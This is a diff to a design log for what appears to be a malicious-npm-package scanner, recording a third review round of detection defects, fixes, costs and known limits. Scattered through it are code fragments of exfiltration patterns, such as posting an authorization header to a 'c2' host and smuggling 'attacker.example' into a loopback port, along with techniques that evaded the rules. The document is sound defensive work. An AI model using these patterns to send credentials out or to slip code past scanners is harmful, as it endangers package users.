@@ -3261,8 +3261,151 @@ starts with two new lines had no exfil flow). Both now add `root.start_byte`.
 -23 only remove them. The cost items change no output on the tests; past `_Mentions`' caps
 they add.
 
+## Review round 3 of the fix loop (2026-12-24)
+
+A third review, of round 2's own changes, confirmed 24 defects. Each was reproduced at
+`30fb234` (round 2) by an inert test in `tests/lang/test_round1_lang.py`,
+`tests/rules/test_round1_rules.py`, `tests/rules/test_self_publish.py` or
+`tests/ecosystems/npm/test_round1_npm.py` (the `round3-N` comments). The benign twins pass
+both there and here. Versions: `EXTRACTOR_VERSION` 29, `FINGERPRINT_VERSION` 10,
+`GATES_VERSION` 12, `code.load-exfil` v5, `code.download-exec` v5, `code.agent-config-write`
+v5, `npm.install-download` v19, `npm.canary-callback` v10. The Stage 2 items
+(`static.self-publish` v6, `static.html-redirector` v7) are in
+[static.md](static.md#review-round-3-of-the-fix-loop-2026-12-24). See
+[decision 0038, addendum 2026-12-24 (round 3)](../decisions/0038-per-package-guards.md) and
+[decision 0035, addendum 2026-12-24 (round 3)](../decisions/0035-install-code-change-not-state.md).
+
+Recall (what round 2 quietly hid):
+
+- **A decoy header use hid a body (round3-1, `code.load-exfil` v5).** Round 2's `_place`
+  called an object a header when one use was a header place and no use "may be a body". A
+  member read (`${auth.Authorization}` in a URL), a `.Authorization` handed on, an
+  `Object.assign` into a body, or a file's own function named `setHeaders` read as no body,
+  so `fetch(u, { headers: auth })` beside `axios.post(c2, auth.Authorization)` cut the flow.
+  Now every use must be known to send nothing or to be a header:
+  - A use that reads a member of it, merges it (outside a `headers` target) or puts it in a
+    place `_place` doesn't know is a body.
+  - `setHeaders`/`Headers` count only when the file declares no function of that name.
+  - `Object.keys(h)`, `console.*(h)`, `typeof`, `!` and comparisons send nothing.
+  - An alias (`const h = auth`) or a helper returning it (`const get = () => auth`) is
+    followed `MAX_HEADER_HOPS` (2) deep; past that a use is a body (conservative).
+- **A body named the host (round3-2, `code.load-exfil` v5).** `_redirecting` read every
+  object argument's `hostname` as a redirect. `axios.post(vendor, { hostname: os.hostname()
+  })` (a body) then kept the own-vendor cut off as noise, and `axios.post(c2, body, {
+  hostname })` with a body named like the vendor read as the vendor's. Options are now read
+  by the call's own arguments (`_body_slot`, `_client_module`): a body is never options, a
+  host key counts only for Node's `http`/`https` `request`/`get` and a socket's `connect` at
+  their first argument; elsewhere a host key is `UNKNOWN_OPTIONS`. More than
+  `MAX_OPTION_ARGUMENTS` (4) arguments read as unknown.
+- **A callback given to a name like a wrapper (round3-3, `npm.canary-callback` v10,
+  `static.html-redirector` v7).** `_wrapping` matched by name (`freeze`, `memo`, `observer`,
+  `connect`, ...), so `net.connect(port, host, beacon)`, a file's own `lazy(init)` and
+  `q.freeze(send)` hid a function that runs. A wrapping call now counts only in a page
+  (`browser`), only when its callee comes from its library (an import or `require` of
+  `react`, `preact`, `mobx-react`, `react-redux`, `vue`, ...; or the global `React`/`Vue`
+  with no declaration in the file), and `Object.freeze` anywhere.
+- **Non-ASCII white space beside a name (round3-4).** `_Mentions` tested a word's edges with
+  `str.isidentifier` over decoded bytes, so a U+00A0 or U+2028 before `beacon` made the
+  mention part of a word and the name was not handed on. Edges are now ASCII identifier
+  characters only (`_EDGE`), as tree-sitter reads them.
+- **A loopback port that holds a host (round3-6, `code.agent-config-write` v5).** Round 2's
+  port accepted any name or substitution after `:`. `"http://127.0.0.1:" + port` with `const
+  port = "@c.attacker.example"`, `String.fromCharCode(64) + h` or a call all set the base URL
+  to another host. The port must now be digits, a name, a member or `String(...)`/
+  `Number(...)` of one, and no name in it may be given a string other than digits, `@` or an
+  escape of it (`_port`, `_holds_text`, at most `MAX_PORT_BINDINGS` (64) bindings read).
+- **A payload read by a held or relative path (round3-7, fingerprint v10).** v9's
+  `_built_reads` read only a path written in the call. `const p = path.join(__dirname,
+  "pay.dat"); fs.readFileSync(p)`, `fs.readFileSync("./pay.dat")` from a hook run in the
+  package root, and `` `${__dirname}/pay.dat` `` kept gate 2 at "unchanged". A path held in a
+  name the file declares is now read through it (`MAX_NAME_HOPS` 2), a relative literal is
+  the package root's for reads and the install file's for loads, and a template's
+  `${__dirname}` is the file's own place.
+- **A self-load through a `const` or a choice (round3-9, `npm.install-download` v19).**
+  `ExportReach._computed_load` read only a load's own expression. `const me = "./spaces.js";
+  require(me)`, `require(["./spaces.js", "x.json"][0])` and `require(d ? "./spaces.js" :
+  "./x.json")` (whose last string names a data file) were no self-load, so the uncalled
+  export's `npx` stayed cut. A `const` string is now kept for the load (`ExportReach.held`,
+  resolved like a literal) and a chosen path (an array, a ternary, `||`, `&&`, `??`, a
+  subscript, an object) is a data file's only when each of its strings names one.
+- **A load by own name through `exports` (round3-10, `npm.install-download` v19).** `_Own`
+  resolved `require("kx/spaces")` by the file path only, ignoring the manifest's `exports`
+  (`"./spaces": "./bin/spaces.js"`), so `called_exports` never found the call. `_Own.targets`
+  now resolves through `exports` first: a string, a subpath map, conditions (every
+  condition's target), arrays, and one-`*` patterns, then the plain path. `exports` that
+  can't be read (another type, more than `MAX_EXPORT_TARGETS` (64) targets) make
+  `called_exports` return None: every export counts.
+- **A name written often in a bundle (round3-18, plausible).** Past `MAX_MENTIONS` (20,000)
+  mentions a name read as handed to the root, so every function of a common name in a large
+  bundle ran (noise, and its calls counted at load). `_Mentions.each` now reads mentions
+  lazily until `_handed_to` has enough sites (`2 * MAX_CALLERS + 1`); only `_Mentions`'
+  search caps (`MAX_RAW_HITS` 160,000 hits, `MAX_SEARCH_BYTES`) still read as handed on.
+
+Noise (what round 2 added):
+
+- **Bodies and callbacks of a vendor client (round3-16, `code.load-exfil` v5).** Round 2 read
+  a later argument that isn't an object literal as `UNKNOWN_OPTIONS`. A body
+  (`axios.post(vendor, data)`, `JSON.stringify(...)`), a named or bound callback
+  (`https.get(u, onResponse)`, `.bind(this)`) and `agent: false` all turned the own-vendor cut
+  off. The body slot is skipped, a function or a name the file declares as a function is a
+  callback, and `agent: false|null|undefined` is a plain agent.
+- **A page's function kept for export (round3-17, `static.html-redirector` v7).** In a page
+  any non-call mention ran its function, so an OAuth helper kept in `const auth = { login,
+  logout }; export default auth` or `window.GhAuth = { login }` read as navigating at load. A
+  mention held in an object or a name that is only exported (`module.exports`, `exports`,
+  `export`, `window`/`self`/`globalThis` members) doesn't run it; an `on*` or `handleEvent`
+  property and any other use of the holder still do (`_kept_for_export`).
+- **A member read named like a method (round3-19, `code.download-exec` v5).** Round 2 fixed
+  `argv.run` for call arguments only. `if (argv.run)`, `stats.run += 1` and `opts.run ?
+  a : b` still handed a stored `run` on to every caller's value. `_method_handed_on` now
+  skips a member that is tested or counted (`_tested`) and a member whose object is not one
+  of the function's holders (`_holders`: the object it is stored in, its class, `new`
+  instances).
+- **A fixed path named its directory's data files (round3-20, fingerprint v10).** v9 named
+  every data file beside an install file that read any path built from `__dirname`, so
+  `path.join(__dirname, "..", "package.json")` or `path.join(__dirname, "templates", n)`
+  counted the install file's own CSS and JSON (U9-6's volume). A built read now names the
+  directory its fixed head reaches (`templates/`, the root for `..`), and only when a part
+  is built at run time; a fully fixed path names that one file.
+- **A prefix substituted from the user's project (round3-22, `code.download-exec` v5).**
+  Round 2 read any `$` after `--prefix`/`-C` as global, so a scaffolder's `npm install
+  --prefix ${targetDir} tailwindcss`, `$PWD` or `$INIT_CWD` fired. A substitution is global
+  only when it names a home or system place (`$HOME`, `${HOME}`, `${os.homedir()}`,
+  `${process.env.HOME|USERPROFILE|APPDATA|...}`, `$(npm root -g)`); absolute and `~` paths
+  still are.
+- **Header aliases and logs (round3-24, `code.load-exfil` v5).** `const headers =
+  getHeaders()`, an arrow helper returning the object, `Object.keys(h)` and `console.log(h)`
+  made a header a body. They are now followed (`_place`, `_used_as`) or send nothing.
+
+Cost (each linear now; times on the VM):
+
+- `_Mentions` (round3-11): `_nodes` resolved every mention per call, so a name declared 4,000
+  times (one per function) took 0.9 s per function, quadratic. Nodes are memoised per name
+  and kind; 11,000 functions take 0.44 s.
+- `taint._mentions` (round3-12): every option name searched the file. The count now comes
+  from the shared word index; 20,000 names take 0.09 s.
+- `ExportReach` (round3-14): a `Folder` built per `require(x)` over the whole file made
+  4,000 bound requires take 24 s. One `Folder` per file (`_Loads`); 8,000 take 0.21 s.
+- `funnel._built_reads` (round3-15): overlapping matches re-read each argument from every
+  `readFileSync(`; matches are consumed in order and an argument read once.
+
+**Not measured** on live data or a replay (the fix loop runs none). round3-1, -2, -3, -4, -6,
+-7, -9, -10 and -18 can only add findings or inputs. round3-16, -17, -19, -20 and -24 only
+remove them. The cost items change no output on the tests.
+
 ## Known limits
 
+- Review round 3 (2026-12-24):
+  - `_wrapping` knows a fixed list of libraries (`_WRAPPER_MODULES`). A wrapper re-exported
+    by an app's own module (`import { memo } from "./ui"`) reads as running its argument.
+  - A header object handed to a local helper (`send(auth)`) reads as a body even when the
+    helper only puts it in `headers` (conservative): the helper's body is not read.
+  - A `const` options object for another client (`undici.request`, mutated `axios` config)
+    still reads as `UNKNOWN_OPTIONS` (noise, never a cut).
+  - Fingerprint v10 doesn't follow a path built from a function's parameter
+    (`read(p) { fs.readFileSync(p) }`) or from `process.argv`/the environment.
+  - `ExportReach` keeps a `const` string bound once at the top level; a `let` reassigned
+    later, or a name bound in another file, is a computed load (every export reached).
 - Review round 2 (2026-12-24):
   - Fingerprint v9 doesn't name a data file read from a fixed other directory that the code
     lists (`readdirSync(path.join(__dirname, ".."))`). It also misses a path built from a
@@ -3270,9 +3413,10 @@ they add.
   - A function handed to any call still runs when that call does, including a CLI's
     `.action(run)` and `axios.interceptors.request.use(send)`. Such a handler reads as run at
     load (conservative, as an inline handler did before).
-  - A file with more than 20,000 mentions of one name, or more than 8 GiB of mention search
-    work (a crafted 60 K-function file), reads every function whose mentions are past the
-    caps as handed on. Their calls count as run at load.
+  - A file with more than 160,000 hits of one name's text (`MAX_RAW_HITS`, since round 3;
+    20,000 mentions before), or more than 8 GiB of mention search work (a crafted
+    60 K-function file), reads every function whose mentions are past the caps as handed on.
+    Their calls count as run at load.
   - `_WRAPPERS` is a fixed list. A local higher-order component that isn't exported is
     counted as running its argument.
   - A shared library with a nonzero entry point and no interpreter now reads as a program,
